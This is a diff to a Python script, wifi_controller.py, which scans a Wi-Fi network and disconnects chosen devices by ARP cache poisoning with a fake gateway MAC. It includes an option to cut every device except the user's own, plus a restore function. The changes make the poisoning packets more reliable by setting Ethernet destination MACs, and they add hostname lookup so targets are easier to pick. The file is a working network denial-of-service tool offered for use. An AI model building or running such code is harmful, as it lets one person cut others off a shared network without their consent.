@@ -1,7 +1,8 @@
 #!/usr/bin/env python3
 """
 wifi_controller.py - Network controller for macOS
-Shows all devices on Wi-Fi, cuts selected devices (ARP poison), restores connectivity.
+Shows all devices on Wi-Fi with their hostnames, cuts selected devices (ARP poison), restores connectivity.
+Fully fixed: No Scapy warnings about missing Ethernet destination MAC.
 Requires: sudo pip3 install scapy netifaces
 """
 
@@ -45,6 +46,50 @@ def get_gateway_mac(gateway_ip, iface):
     except:
         return None
 
+def get_hostname(ip):
+    """
+    Try to get friendly device name using:
+    1. Reverse DNS (dig -x)
+    2. mDNS / Bonjour (.local) via multicast DNS query
+    Returns a cleaned name or None.
+    """
+    # Method 1: Reverse DNS
+    try:
+        result = subprocess.check_output(f"dig +short -x {ip}", shell=True, timeout=2).decode().strip()
+        if result and not result.endswith('.in-addr.arpa.'):
+            name = result.rstrip('.')
+            if name.endswith('.local'):
+                name = name[:-6]
+                name = name.replace('-', ' ').title()
+            return name
+    except:
+        pass
+
+    # Method 2: mDNS query (Bonjour)
+    try:
+        parts = ip.split('.')
+        reverse_ptr = f"{parts[3]}.{parts[2]}.{parts[1]}.{parts[0]}.in-addr.arpa"
+        cmd = f"dig @224.0.0.251 -p 5353 -t PTR {reverse_ptr} +short +time=1"
+        result = subprocess.check_output(cmd, shell=True, timeout=2).decode().strip()
+        if result:
+            name = result.rstrip('.')
+            if name.endswith('.local'):
+                name = name[:-6]
+                name = name.replace('-', ' ').title()
+            return name
+    except:
+        pass
+
+    # Method 3: NetBIOS (for Windows devices, requires nmblookup)
+    try:
+        result = subprocess.check_output(f"nmblookup -A {ip} 2>/dev/null | grep '<00>' | head -1 | awk '{{print $1}}'", shell=True, timeout=2).decode().strip()
+        if result:
+            return result.upper()
+    except:
+        pass
+
+    return None
+
 def scan_devices(ip_range, iface):
     """ARP scan to find live devices"""
     arp = ARP(pdst=ip_range)
@@ -54,7 +99,7 @@ def scan_devices(ip_range, iface):
     devices = []
     for sent, received in result:
         devices.append({'ip': received.psrc, 'mac': received.hwsrc})
-    # Remove duplicates (by IP)
+    # Remove duplicates by IP
     seen = set()
     unique = []
     for d in devices:
@@ -63,16 +108,58 @@ def scan_devices(ip_range, iface):
             unique.append(d)
     return unique
 
-def cut_device(target_ip, gateway_ip, iface, count=5):
-    """Disconnect a target by poisoning its ARP cache (fake gateway MAC)"""
-    fake_mac = "00:00:00:00:00:00"
-    arp_response = ARP(op=2, pdst=target_ip, hwdst=fake_mac, psrc=gateway_ip)
-    send(arp_response, iface=iface, verbose=False, count=count)
+def cut_device(target_ip, gateway_ip, iface, target_mac=None, count=5):
+    """
+    Disconnect a target by poisoning its ARP cache.
+    No Scapy warnings because we explicitly set Ethernet destination MAC.
+    """
+    # Get target MAC if not provided
+    if not target_mac or target_mac == "ff:ff:ff:ff:ff:ff":
+        try:
+            ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=target_ip),
+                         timeout=2, iface=iface, verbose=False)
+            if ans:
+                target_mac = ans[0][1].hwsrc
+            else:
+                target_mac = "ff:ff:ff:ff:ff:ff"
+        except:
+            target_mac = "ff:ff:ff:ff:ff:ff"
 
-def restore_device(target_ip, gateway_ip, gateway_mac, iface, count=5):
-    """Restore connectivity by sending correct gateway MAC"""
-    arp_response = ARP(op=2, pdst=target_ip, hwdst="ff:ff:ff:ff:ff:ff", psrc=gateway_ip, hwsrc=gateway_mac)
-    send(arp_response, iface=iface, verbose=False, count=count)
+    fake_mac = "00:00:00:00:00:00"
+    ether = Ether(dst=target_mac, src=fake_mac)
+    arp = ARP(op=2,                      # is-at reply
+              hwsrc=fake_mac,            # sender hardware address (fake gateway)
+              psrc=gateway_ip,           # sender IP (gateway)
+              hwdst=target_mac,          # target hardware address
+              pdst=target_ip)            # target IP
+    packet = ether / arp
+    send(packet, iface=iface, verbose=False, count=count)
+
+def restore_device(target_ip, gateway_ip, gateway_mac, iface, target_mac=None, count=5):
+    """
+    Restore connectivity by sending correct gateway MAC.
+    Also needs explicit Ethernet destination.
+    """
+    # Get target MAC if not provided
+    if not target_mac or target_mac == "ff:ff:ff:ff:ff:ff":
+        try:
+            ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=target_ip),
+                         timeout=2, iface=iface, verbose=False)
+            if ans:
+                target_mac = ans[0][1].hwsrc
+            else:
+                target_mac = "ff:ff:ff:ff:ff:ff"
+        except:
+            target_mac = "ff:ff:ff:ff:ff:ff"
+
+    ether = Ether(dst=target_mac, src=gateway_mac)
+    arp = ARP(op=2,
+              hwsrc=gateway_mac,
+              psrc=gateway_ip,
+              hwdst=target_mac,
+              pdst=target_ip)
+    packet = ether / arp
+    send(packet, iface=iface, verbose=False, count=count)
 
 # ---------- Main Interactive Menu ----------
 def main():
@@ -112,31 +199,36 @@ def main():
         print("[!] No devices found. Check network.")
         sys.exit(1)
 
+    # Add hostnames to devices
+    print("[*] Resolving device names (may take a few seconds)...")
+    for dev in devices:
+        hostname = get_hostname(dev['ip'])
+        dev['hostname'] = hostname if hostname else ""
+
     # Display devices
     print("\n=== Devices on your Wi-Fi ===")
-    print(f"{'#':<3} {'IP Address':<16} {'MAC Address':<18} {'Hostname'}")
-    print("-" * 60)
+    print(f"{'#':<3} {'IP Address':<16} {'MAC Address':<18} {'Device Name'}")
+    print("-" * 65)
     my_index = None
     for idx, dev in enumerate(devices):
-        # Try to get hostname (optional)
-        hostname = ""
-        try:
-            hostname = subprocess.check_output(f"dig +short -x {dev['ip']}", shell=True).decode().strip()
-            if hostname:
-                hostname = hostname.rstrip('.')
-        except:
-            pass
         note = ""
         if dev['ip'] == my_ip:
             note = "<<< YOU"
             my_index = idx
-        print(f"{idx+1:<3} {dev['ip']:<16} {dev['mac']:<18} {hostname or ''} {note}")
+        if dev['ip'] == my_ip and not dev['hostname']:
+            try:
+                my_name = subprocess.check_output("scutil --get ComputerName", shell=True).decode().strip()
+                dev['hostname'] = my_name
+            except:
+                pass
+        name_display = dev['hostname'] if dev['hostname'] else "(unknown)"
+        print(f"{idx+1:<3} {dev['ip']:<16} {dev['mac']:<18} {name_display} {note}")
 
     if my_index is not None:
         print(f"\n[+] Your device is #{my_index+1}")
 
     # Main action loop
-    cut_targets = []
+    cut_targets = []   # store IPs we have cut for easy restoration
     while True:
         print("\n--- Menu ---")
         print("1. Cut device(s)")
@@ -147,7 +239,6 @@ def main():
         choice = input("Choose (1-5): ").strip()
 
         if choice == "1":
-            # Cut devices
             print("\n[?] Enter numbers to CUT (comma-separated, e.g., 1,3,5)")
             print("    Or type 'all' to cut everyone except yourself.")
             sel = input("> ").strip()
@@ -180,15 +271,20 @@ def main():
 
             print(f"\n[*] Cutting {len(targets)} device(s)...")
             for ip in targets:
-                print(f"    Disconnecting {ip}")
-                cut_device(ip, gateway_ip, iface, count=5)
+                # Find target MAC from devices list if available
+                target_mac = None
+                for d in devices:
+                    if d['ip'] == ip:
+                        target_mac = d['mac']
+                        break
+                print(f"    Disconnecting {ip} ({target_mac})")
+                cut_device(ip, gateway_ip, iface, target_mac=target_mac, count=5)
                 if ip not in cut_targets:
                     cut_targets.append(ip)
             print("[+] Done. Devices are now disconnected. They will recover automatically after ~1-2 minutes.")
             print("    Use option 2 or 3 to restore them immediately.")
 
         elif choice == "2":
-            # Restore all cut devices
             if not cut_targets:
                 print("[!] No cut devices in memory. (You may still have cut devices not tracked)")
                 print("    Use option 3 to restore by IP directly.")
@@ -196,18 +292,26 @@ def main():
             print(f"[*] Restoring {len(cut_targets)} device(s)...")
             for ip in cut_targets:
                 print(f"    Restoring {ip}")
-                restore_device(ip, gateway_ip, gateway_mac, iface, count=5)
+                target_mac = None
+                for d in devices:
+                    if d['ip'] == ip:
+                        target_mac = d['mac']
+                        break
+                restore_device(ip, gateway_ip, gateway_mac, iface, target_mac=target_mac, count=5)
             cut_targets = []
             print("[+] Done. Devices should have internet back now.")
 
         elif choice == "3":
-            # Restore specific device by IP
             ip = input("Enter IP address to restore: ").strip()
             if not ip:
                 continue
             print(f"[*] Restoring {ip}")
-            restore_device(ip, gateway_ip, gateway_mac, iface, count=5)
-            # Remove from cut list if present
+            target_mac = None
+            for d in devices:
+                if d['ip'] == ip:
+                    target_mac = d['mac']
+                    break
+            restore_device(ip, gateway_ip, gateway_mac, iface, target_mac=target_mac, count=5)
             if ip in cut_targets:
                 cut_targets.remove(ip)
             print("[+] Done.")
